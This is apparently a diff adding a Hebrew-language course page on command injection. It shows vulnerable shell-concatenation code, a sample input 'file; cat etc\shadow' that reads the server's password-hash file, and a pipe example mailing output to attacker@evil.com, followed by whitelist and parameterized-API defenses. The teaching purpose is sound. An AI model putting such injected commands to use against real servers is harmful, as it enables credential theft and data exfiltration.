@@ -1,0 +1,293 @@
+            <!-- TAB 3: Command Injection -->
+            <section id="tab-cmd" class="tab-content animate-fade-in">
+                <div class="content-wrapper bg-white p-8 rounded-3xl shadow-sm mb-8 border border-slate-200">
+                    <header class="mb-8 border-b pb-6">
+                        <div class="flex items-center gap-3 text-sm font-bold text-emerald-600 mb-2">
+                            <span class="bg-emerald-100 text-emerald-800 py-1 px-3 rounded-full">פרק 6 • יחידה 6.3</span>
+                            <span>חולשות מתווך ופגיעות שורת הפקודה</span>
+                        </div>
+                        <h2 class="text-4xl font-black text-slate-800 tracking-tight mb-2">החדרת פקודות (Command Injection)</h2>
+                        <p class="text-slate-500 text-lg">האפליקציה כמתווכת עיוורת מול מערכת ההפעלה, מפרידי פקודות (Semicolon), מקרה הבוחן SendMail, וכשלי רשימות שחורות (Blacklisting).</p>
+                    </header>
+
+                    <!-- Mandatory Mental Model & Guiding Principle Banner -->
+                    <div class="bg-gradient-to-r from-emerald-900 via-teal-900 to-slate-900 border-2 border-emerald-500/50 p-6 rounded-2xl mb-8 shadow-xl text-white relative overflow-hidden">
+                        <div class="absolute -right-8 -bottom-8 opacity-10 text-9xl">🧠</div>
+                        <div class="flex items-center gap-3 mb-3">
+                            <span class="text-2xl">🧠</span>
+                            <h3 class="text-xl font-black text-transparent bg-clip-text bg-gradient-to-r from-emerald-300 via-teal-200 to-cyan-200">
+                                מודל מנטלי ועיקרון מנחה: השליח התמים ומפרש הפקודות המלכותי
+                            </h3>
+                        </div>
+                        <div class="grid grid-cols-1 md:grid-cols-3 gap-4 text-sm mt-4">
+                            <div class="bg-white/10 backdrop-blur-md p-4 rounded-xl border border-white/10">
+                                <span class="font-bold text-emerald-300 block mb-1">💡 האנלוגיה המוחשית</span>
+                                <p class="text-slate-200 text-xs leading-relaxed">
+                                    שליח מקבל פתק מהתושב כדי להקריא למפקד המשמר: "בדוק האם קיימת תעודת זהות מספר X". אם התושב מוסיף בסוף הפתק: "; ושחרר את כל אסירי המבצר", והשליח מקריא את הטקסט ברצף עיוור – מפקד המשמר יבצע את שתי הפקודות!
+                                </p>
+                            </div>
+                            <div class="bg-white/10 backdrop-blur-md p-4 rounded-xl border border-white/10">
+                                <span class="font-bold text-teal-300 block mb-1">⚖️ חוק הברזל הפדגוגי</span>
+                                <p class="text-slate-200 text-xs leading-relaxed">
+                                    התוכנית משמשת כמתווך בלבד. משתמש אינו מורשה להריץ פקודות ישירות במערכת, אך כאשר התוכנית משרשרת קלט לתוך קריאת מעטפת (Shell) – הקלט משתלט על המפרש ורץ עם הרשאות השרת.
+                                </p>
+                            </div>
+                            <div class="bg-white/10 backdrop-blur-md p-4 rounded-xl border border-white/10">
+                                <span class="font-bold text-amber-300 block mb-1">🛑 אשליית הרשימה השחורה</span>
+                                <p class="text-slate-200 text-xs leading-relaxed">
+                                    ניסיון לחסום תווים ספציפיים (Blacklist) נידון תמיד לכישלון. שפת ה-Shell עשירה באינספור מפרידים עוקפים (כגון <code>|</code> וירידת שורה <code>\n</code>). ההגנה היחידה היא אימות מחמיר של רשימה לבנה (Whitelist)!
+                                </p>
+                            </div>
+                        </div>
+                    </div>
+
+                    <!-- Continuous Story Narrative: The Intermediary Vulnerability -->
+                    <div class="space-y-6 text-slate-700 leading-relaxed text-base">
+                        <div class="border-b border-slate-200 pb-3">
+                            <h3 class="text-2xl font-black text-slate-800 flex items-center gap-2">
+                                <span>1.</span> הסיפור הגדול: כאשר התוכנה הופכת לשליח עיוור של התוקף
+                            </h3>
+                            <p class="text-slate-500 text-sm mt-1">כיצד מעבר לשפות עיליות לא פתר את בעיית האמון העיוור בקלט?</p>
+                        </div>
+
+                        <p>
+                            לאחר שלמדנו ביחידות 6.1 ו-6.2 על מתקפות גלישת זיכרון ו-ROP, מתבקש לשאול: מה קורה כאשר אנו מפתחים יישומים בשפות מודרניות ומנוהלות – שפות שבהן אין מצביעי זיכרון גלויים ואין מחסנית שניתן לדרוס?
+                            מתברר שכאשר מהנדסי תוכנה מוגנים מפני באגים ברמת החומרה, הם לעיתים קרובות שוכחים את חוק הברזל של אבטחת מידע: <strong>קלט שמקורו במשתמש לעולם אינו מהימן!</strong>
+                        </p>
+                        <p>
+                            במערכות רבות, היישום פועל כ<strong>מתווך (Intermediary)</strong> בין המשתמש הפשוט לבין שירותי מערכת ההפעלה של השרת. למשתמש רגיל אין גישה לשורת הפקודה (Terminal/Shell) של השרת, אך האפליקציה מעוניינת להציע לו שירות נוח – למשל בדיקת זמינות קובץ, המרת פורמט של תמונה או בדיקת קישוריות רשת (Ping).
+                        </p>
+                        <p>
+                            כדי לבצע פעולות אלו במהירות, מפתחים רבים מתפתים לקצר תהליכים: במקום להשתמש בספריות ייעודיות, הם פשוט מפעילים את שורת הפקודה של מערכת ההפעלה (באמצעות פונקציות כמו <code>system()</code>, <code>popen()</code>, או <code>exec()</code>) ומשרשרים את הקלט שהמשתמש הזין היישר לתוך מחרוזת הפקודה!
+                        </p>
+
+                        <!-- Concept Section 2: The Core Vulnerable Scenario -->
+                        <div class="border-b border-slate-200 pb-3 mt-10">
+                            <h3 class="text-2xl font-black text-slate-800 flex items-center gap-2">
+                                <span>2.</span> אנטומיה של תרחיש פגיע: ניתוח קוד בדיקת קבצים
+                            </h3>
+                            <p class="text-slate-500 text-sm mt-1">כיצד שרשור מחרוזת תמים מאפשר הזרקת פקודות מערכת הרסניות?</p>
+                        </div>
+
+                        <p>
+                            נבחן את דוגמת הקוד הקלאסית המופיעה בסילבוס הקורס: שרת שנועד לאפשר למשתמש לבדוק האם קובץ מסוים קיים במערכת הקבצים של השרת:
+                        </p>
+
+                        <!-- Code Box from Study Guide (Light & Elegant) -->
+                        <div class="my-6 p-5 bg-slate-50 rounded-2xl border border-slate-200 text-slate-800 font-mono text-xs md:text-sm shadow-xs">
+                            <div class="text-slate-600 font-bold mb-3 border-b border-slate-200 pb-2 flex items-center justify-between font-sans text-xs">
+                                <span>💻 קוד שרת תמים המבצע קריאת מעטפת (Shell Call):</span>
+                                <span class="bg-rose-100 text-rose-800 px-2.5 py-0.5 rounded-full font-mono font-bold text-xs border border-rose-200">Vulnerable Code</span>
+                            </div>
+                            <pre class="text-slate-800 overflow-x-auto leading-relaxed"><code>file_name = GetFileName();               // שורה 1: קבלת שם הקובץ מהמשתמש
+syscall ("ls " + file_name + " &gt; output"); // שורה 2: קריאת מעטפת לביצוע פקודת ls ושמירת הפלט
+print output;                            // שורה 3: החזרת תוכן הפלט למשתמש</code></pre>
+                        </div>
+
+                        <p>
+                            המתכנת הניח בתמימות שהמשתמש יזין שם קובץ תקין, כמו <code>report.txt</code>. במקרה כזה, הפקודה שתרוץ במעטפת תהיה:
+                            <br><code class="text-emerald-700 font-bold bg-emerald-50 px-2 py-0.5 rounded">ls report.txt &gt; output</code>
+                            והכל יפעל כשורה.
+                        </p>
+                        <p>
+                            אך מה קורה כאשר תוקף מבין שורת הפקודה מזין קלט מחושב?
+                            בשפות מעטפת (Unix Shell / Bash / Windows cmd), התו <strong>נקודה-פסיק (Semicolon - <code>;</code>)</strong> משמש כמפריד פקודות. הוא מסמן למפרש המעטפת שפקודה אחת הסתיימה, ומיד לאחריה מתחילה פקודה עצמאית חדשה לגמרי!
+                        </p>
+                        <p>
+                            התוקף מזין את הקלט הבא:
+                            <br><code class="text-rose-700 font-bold bg-rose-50 px-2 py-0.5 rounded">file; cat etc\shadow</code>
+                        </p>
+                        <p>
+                            השרת משרשר את הקלט בעיוורון, ושולח למעטפת את המחרוזת המלאה:
+                            <br><code class="text-amber-800 font-bold bg-amber-50 px-2 py-0.5 rounded">ls file; cat etc\shadow &gt; output</code>
+                        </p>
+                        <p>
+                            כעת מפרש ה-Shell מפענח את השורה כשתי פקודות נפרדות:
+                            ראשית הוא מריץ <code>ls file</code> (שאולי נכשלת או מציגה תוצאה שגרתית), ומיד לאחר מכן הוא מריץ את הפקודה השנייה: <code>cat etc\shadow &gt; output</code>!
+                            הפלט של קובץ הסיסמאות המוצפנות של השרת נשפך אל תוך קובץ ה-output, ובשורה 3 השרת מדפיס אותו בחזרה למסך של התוקף. התוקף גנב את קובץ הגיבובים של כל משתמשי השרת מבלי שהייתה לו גישת מסוף כלל!
+                        </p>
+
+                        <!-- VISUAL AID 1: Command Injection Pipeline (Light, Soft Palette) -->
+                        <div class="my-8 p-6 md:p-8 bg-gradient-to-br from-slate-50 via-rose-50/30 to-amber-50/20 rounded-3xl border-2 border-rose-200/90 shadow-sm text-slate-800">
+                            <div class="flex flex-col sm:flex-row sm:items-center justify-between border-b border-rose-200/80 pb-4 mb-6 gap-3">
+                                <div>
+                                    <div class="text-xs font-bold text-rose-800 uppercase tracking-wider mb-1">עזר גרפי 6.3 א' • שרשרת התקיפה של Command Injection</div>
+                                    <h4 class="text-xl md:text-2xl font-black text-slate-900">תרשים זרימה ארכיטקטוני: מפירוק הפקודה במעטפת ועד להדלפת נתוני שרת רגישים</h4>
+                                </div>
+                                <span class="bg-rose-100 text-rose-800 text-xs px-3.5 py-1.5 rounded-full border border-rose-300 font-bold self-start sm:self-auto shrink-0">
+                                    Shell Semicolon Injection
+                                </span>
+                            </div>
+
+                            <div class="grid grid-cols-1 md:grid-cols-3 gap-5 font-sans">
+                                <div class="p-5 bg-white rounded-2xl border-2 border-rose-100 shadow-xs flex flex-col justify-between">
+                                    <div>
+                                        <div class="text-rose-900 font-bold text-sm mb-2 flex items-center gap-2">
+                                            <span class="w-6 h-6 rounded-full bg-rose-100 text-rose-800 flex items-center justify-center text-xs font-black">1</span>
+                                            <span>קלט התוקף המניפולטיבי</span>
+                                        </div>
+                                        <p class="text-slate-600 text-xs md:text-sm mb-3 leading-relaxed">
+                                            במקום שם קובץ תמים, מוזן תו פיצול המעטפת <code>;</code> יחד עם פקודת הדלפה:
+                                        </p>
+                                    </div>
+                                    <div class="p-3 bg-rose-50 rounded-xl text-rose-950 font-mono text-xs md:text-sm font-bold border border-rose-200 text-center">
+                                        file; cat etc\shadow
+                                    </div>
+                                </div>
+
+                                <div class="p-5 bg-white rounded-2xl border-2 border-amber-100 shadow-xs flex flex-col justify-between">
+                                    <div>
+                                        <div class="text-amber-900 font-bold text-sm mb-2 flex items-center gap-2">
+                                            <span class="w-6 h-6 rounded-full bg-amber-100 text-amber-800 flex items-center justify-center text-xs font-black">2</span>
+                                            <span>פענוח ופיצול מפרש ה-Shell</span>
+                                        </div>
+                                        <p class="text-slate-600 text-xs md:text-sm mb-3 leading-relaxed">
+                                            המפרש מזהה נקודה-פסיק כסיום פקודה ומפצל את השורה לשתי פעולות רציפות:
+                                        </p>
+                                    </div>
+                                    <div class="p-3 bg-amber-50 rounded-xl text-amber-950 font-mono text-xs md:text-sm font-bold border border-amber-200 text-center">
+                                        ls file ; cat etc\shadow &gt; output
+                                    </div>
+                                </div>
+
+                                <div class="p-5 bg-white rounded-2xl border-2 border-emerald-100 shadow-xs flex flex-col justify-between">
+                                    <div>
+                                        <div class="text-emerald-900 font-bold text-sm mb-2 flex items-center gap-2">
+                                            <span class="w-6 h-6 rounded-full bg-emerald-100 text-emerald-800 flex items-center justify-center text-xs font-black">3</span>
+                                            <span>הדלפת המידע הרגיש ב-output</span>
+                                        </div>
+                                        <p class="text-slate-600 text-xs md:text-sm mb-3 leading-relaxed">
+                                            השרת מריץ את פקודת ההדלפה בהרשאותיו ומחזיר את נתוני ה-Shadow למסך התוקף:
+                                        </p>
+                                    </div>
+                                    <div class="p-3 bg-emerald-50 rounded-xl text-emerald-950 font-mono text-xs md:text-sm font-bold border border-emerald-200 text-center">
+                                        print output &rarr; נתוני Shadow!
+                                    </div>
+                                </div>
+                            </div>
+
+                            <!-- Shell Metacharacters Classification -->
+                            <div class="mt-6 pt-5 border-t border-rose-200/80">
+                                <h5 class="text-xs font-bold text-slate-700 uppercase tracking-wider mb-3">משפחות תווי המעטפת המסוכנים והשלכותיהם:</h5>
+                                <div class="grid grid-cols-1 md:grid-cols-3 gap-3 text-xs md:text-sm font-sans">
+                                    <div class="p-3 bg-white/90 rounded-xl border border-slate-200">
+                                        <strong class="text-rose-800 block mb-1">🔗 מפרידי פקודות:</strong>
+                                        <code>;</code> (רציף), <code>&amp;&amp;</code> (התניה בהצלחה), <code>||</code> (התניה בכישלון)
+                                    </div>
+                                    <div class="p-3 bg-white/90 rounded-xl border border-slate-200">
+                                        <strong class="text-amber-800 block mb-1">📤 ניתוב פלט וקלט:</strong>
+                                        <code>&gt;</code> (כתיבה/דריסה), <code>&gt;&gt;</code> (הוספה לסוף קובץ), <code>&lt;</code> (קריאת קלט)
+                                    </div>
+                                    <div class="p-3 bg-white/90 rounded-xl border border-slate-200">
+                                        <strong class="text-teal-800 block mb-1">🔀 צינורות תקשורת (Pipes):</strong>
+                                        <code>|</code> (העברת פלט פקודה ישירות כקלט לפקודה הבאה בתהליך)
+                                    </div>
+                                </div>
+                            </div>
+                        </div>
+
+                        <!-- Subsection 3: The SendMail Case Study & Metacharacters -->
+                        <div class="border-b border-slate-200 pb-3 mt-10">
+                            <h3 class="text-2xl font-black text-slate-800 flex items-center gap-2">
+                                <span>3.</span> מקרה הבוחן ההיסטורי: שרת הדואר SendMail ומגוון תווי המעטפת
+                            </h3>
+                            <p class="text-slate-500 text-sm mt-1">כיצד פגיעות החדרת פקודות ב-Unix זעזעה את האינטרנט הראשוני?</p>
+                        </div>
+
+                        <p>
+                            אחת הדוגמאות המפורסמות בהיסטוריה של אבטחת מידע, המהווה חומר חובה בסילבוס הקורס, היא הפגיעות בשרת הדואר הוותיק <strong>SendMail</strong> בסביבת יוניקס.
+                            מערכת SendMail אפשרה עיבוד דואר אוטומטי, ובאחד מרכיביה אפשרה למשתמשים לשלוח הודעות דואר תוך הזנת כתובת נמען. הקוד הפנימי של התוכנית שרשר את כתובת הנמען ישירות לתוך פקודת מעטפת ששיגרה את ההודעה.
+                        </p>
+                        <p>
+                            תוקפים מתוחכמים הבחינו ששורת המעטפת של SendMail מקבלת לא רק אותיות, אלא גם תווי בקרה מיוחדים של יוניקס. מעבר לתו הנקודה-פסיק (<code>;</code>), סביבת ה-Shell תומכת בשפע של <strong>תווי מטא (Metacharacters)</strong> נוספים המאפשרים לשרשר ולנתב פקודות:
+                        </p>
+                        <ul class="list-disc list-inside space-y-2 pr-2 text-slate-700 text-sm">
+                            <li><strong>צינור (Pipe - <code>|</code>):</strong> מעביר את הפלט של פקודה אחת ישירות לקלט של פקודה שנייה (למשל <code>file | mail attacker@evil.com</code>).</li>
+                            <li><strong>אופרטורים לוגיים (<code>&amp;&amp;</code> ו-<code>||</code>):</strong> מאפשרים הרצת פקודה שנייה מותנית בהצלחת או כישלון הפקודה הראשונה.</li>
+                            <li><strong>ירידת שורה (Newline - <code>\n</code>):</strong> מפרש ה-Shell רואה בירידת שורה סיום פקודה בדיוק כמו נקודה-פסיק.</li>
+                            <li><strong>הרצה מוטבעת (Backticks או <code>$(command)</code>):</strong> גורם למעטפת להריץ תחילה את הפקודה שבסוגריים ולהשתמש בתוצאתה כחלק מהפקודה החיצונית.</li>
+                        </ul>
+                        <p>
+                            במקרה של SendMail, תוקפים ניצלו תווי בקרה אלו כדי לשגר פקודות מערכת עצמאיות עם הרשאות השרת, ובכך השיגו גישת שליטה מרחוק במערכות יוניקס רבות ברחבי העולם.
+                        </p>
+
+                        <!-- Subsection 4: Defenses - Why Blacklisting Fails and Whitelisting is King -->
+                        <div class="border-b border-slate-200 pb-3 mt-10">
+                            <h3 class="text-2xl font-black text-slate-800 flex items-center gap-2">
+                                <span>4.</span> מתודולוגיית ההגנה: אשליית הרשימה השחורה מול רשימה לבנה ו-API בטוח
+                            </h3>
+                            <p class="text-slate-500 text-sm mt-1">מדוע חסימת תווים ספציפיים נידונה תמיד לכישלון?</p>
+                        </div>
+
+                        <!-- Interactive Simulation Launch Box -->
+                        <div class="concept-box relative bg-gradient-to-r from-emerald-50 via-teal-50 to-slate-50 border-2 border-emerald-300 p-6 rounded-2xl my-6 shadow-sm">
+                            <button onclick="openSingleSim('sim-wrapper-6-3', '💻 מעבדת החדרת פקודות, מפרידי Shell ורשימות סינון')"
+                                class="absolute top-4 left-4 w-12 h-12 bg-emerald-100 hover:bg-emerald-200 text-emerald-700 rounded-full flex items-center justify-center shadow-md border border-emerald-300 transition-all hover:scale-110 z-10 group cursor-pointer"
+                                title="פתח מעבדה אינטראקטיבית">
+                                <span class="text-xl transform group-hover:rotate-12 transition-transform">🕹️</span>
+                            </button>
+                            <h4 class="font-bold text-emerald-950 text-lg mb-2 flex items-center gap-2">
+                                <span>🛡️</span> מעבדת החדרת פקודות ובחינת מנגנוני סינון
+                            </h4>
+                            <p class="text-slate-700 text-sm leading-relaxed mb-4 pl-14">
+                                לחצו על כפתור המעבדה כדי להתנסות בהזנת מפרידי פקודות שונים (<code>;</code>, <code>|</code>, <code>&amp;&amp;</code>), לחזות בכישלונה של רשימה שחורה תמימה, ולבחון כיצד רשימה לבנה וקריאות מערכת ישירות בולמות את ההזרקה באופן הרמטי!
+                            </p>
+
+                            <div class="space-y-4 text-slate-700 text-sm leading-relaxed">
+                                <div class="bg-white p-5 rounded-xl border border-rose-200 shadow-xs">
+                                    <div class="flex items-center gap-2 mb-2">
+                                        <span class="text-xl">❌</span>
+                                        <h5 class="font-bold text-rose-950 text-base">כשלי הרשימה השחורה (The Failure of Blacklisting)</h5>
+                                    </div>
+                                    <p>
+                                        האינסטינקט הראשון של מתכנתים רבים כשהם מגלים שתו הנקודה-פסיק (<code>;</code>) מסוכן, הוא לכתוב קוד שמסנן אותו: "אם הקלט מכיל נקודה-פסיק – חסום אותו".
+                                        זוהי גישת ה<strong>רשימה השחורה (Blacklist)</strong> – והיא נחשבת לאחת הטעויות הנפוצות והמסוכנות ביותר באבטחת מידע. מדוע?
+                                        מכיוון ששפת המעטפת עשירה מדי! ברגע שהמתכנת חוסם <code>;</code>, התוקף ישתמש ב-<code>|</code>. אם ייחסם <code>|</code>, התוקף ישתמש ב-<code>&amp;&amp;</code>. אם ייחסם <code>&amp;&amp;</code>, התוקף ישתמש בתו ירידת שורה (<code>\n</code>), ברווחים מקודדים או בתווי הרצה מוטבעים. בלתי אפשרי לחזות מראש את כל הדרכים שבהן מפרש שפה מורכב עשוי לפרש תווים מיוחדים.
+                                    </p>
+                                </div>
+
+                                <div class="bg-white p-5 rounded-xl border border-emerald-200 shadow-xs">
+                                    <div class="flex items-center gap-2 mb-2">
+                                        <span class="text-xl">✅</span>
+                                        <h5 class="font-bold text-emerald-950 text-base">הפתרונות ההנדסיים הנכונים: רשימה לבנה ומעקף המעטפת</h5>
+                                    </div>
+                                    <p class="mb-3">
+                                        <strong>1. רשימה לבנה מחמירה (Strict Whitelisting):</strong> במקום לנסות להגדיר מה אסור, אנו מגדירים באופן בלעדי מה מותר! אם אנו מצפים לשם קובץ, נתיר אך ורק אותיות ומספרים באנגלית (<code>[a-zA-Z0-9]</code>) ונקודה אחת. כל תו אחר – ללא יוצא מן הכלל – גורר דחייה מיידית של הקלט.
+                                    </p>
+                                    <p>
+                                        <strong>2. הימנעות מקריאה למפרש ה-Shell (Safe Parameterized APIs):</strong> הדרך הבטוחה והמקצועית ביותר היא לעקוף כליל את מפרש הפקודות. במקום להשתמש בפונקציות שמזמנות Shell (כמו <code>system</code>), משתמשים בפונקציות מערכת ישירות (כגון משפחת <code>execv</code> בלינוקס או <code>CreateProcess</code> בווינדוס), שבהן הפקודה ושם הקובץ מועברים כפרמטרים מבודדים במערך נפרד. במצב זה, גם אם המשתמש יזין נקודה-פסיק או פקודות שלמות, מערכת ההפעלה תתייחס לכל הקלט כשם קובץ בודד ותחפש קובץ ששמו המילולי מכיל נקודה-פסיק – ללא שום הפעלה של פקודות נוספות!
+                                    </p>
+                                </div>
+                            </div>
+                        </div>
+
+                        <!-- Forward Narrative Bridge: Transition to 6.4 SQL Injection -->
+                        <div class="bg-gradient-to-r from-emerald-950 via-slate-900 to-teal-950 border-2 border-emerald-500/60 p-6 rounded-2xl my-8 text-white shadow-lg">
+                            <div class="flex items-center gap-3 mb-2">
+                                <span class="text-2xl">⚡</span>
+                                <h4 class="text-xl font-black text-emerald-300">הגשר הנרטיבי: ממפרש שורת הפקודה – למפרש שאילתות מסדי הנתונים</h4>
+                            </div>
+                            <p class="text-slate-200 text-sm leading-relaxed mb-3">
+                                שימו לב לדפוס העמוק שמתגלה כאן: הפגיעות ב-Command Injection לא נבעה מבאג בחומרה, אלא מכך ש<strong>מפרש השפה (ה-Shell) לא ידע להבדיל בין קוד לבין נתונים</strong>. המתכנת שרשר מחרוזת קלט גולמית לתוך הוראת ביצוע, ותו בודד (<code>;</code>) הפך את הנתון לפקודה.
+                            </p>
+                            <p class="text-slate-200 text-sm leading-relaxed">
+                                כעת, חשבו על מערכות המידע המודרניות: רוב המידע הארגוני אינו מאוחסן בקובצי טקסט של מערכת ההפעלה, אלא בתוך <strong>מסדי נתונים יחסיים (Relational Databases)</strong> המנוהלים באמצעות שפת השאילתות <strong>SQL</strong>.
+                                מה יקרה כאשר מתכנת יחזור על אותה שגיאה בדיוק, וישרשר קלט משתמש היישר לתוך שאילתת SQL?
+                                התשובה היא אחת הפגיעויות הנפוצות והידועות ביותר בעולם הרשת: <strong>הזרקות SQL (SQL Injection)</strong>, שבה נעמיק כעת ביחידה 6.4!
+                            </p>
+                        </div>
+                    </div>
+
+                    <!-- Bottom Tab Navigation Bar -->
+                    <div class="mt-12 pt-6 border-t border-slate-200 flex items-center justify-between">
+                        <button onclick="showTab('tab-rop')" class="py-2.5 px-6 rounded-xl bg-slate-200 hover:bg-slate-300 text-slate-700 font-bold text-sm shadow-xs transition-all flex items-center gap-2 cursor-pointer">
+                            <span class="font-mono text-base">→</span>
+                            <span>ליחידה הקודמת: 6.2 תכנות מונחה-חזרה (ROP)</span>
+                        </button>
+                        <button onclick="showTab('tab-sqli')" class="py-2.5 px-6 rounded-xl bg-emerald-600 hover:bg-emerald-700 text-white font-bold text-sm shadow-md hover:shadow-emerald-500/20 transition-all flex items-center gap-2 cursor-pointer">
+                            <span>ליחידה הבאה: 6.4 הזרקות SQL‏ (SQLi)</span>
+                            <span class="font-mono text-base">←</span>
+                        </button>
+                    </div>
+                </div>
+            </section>
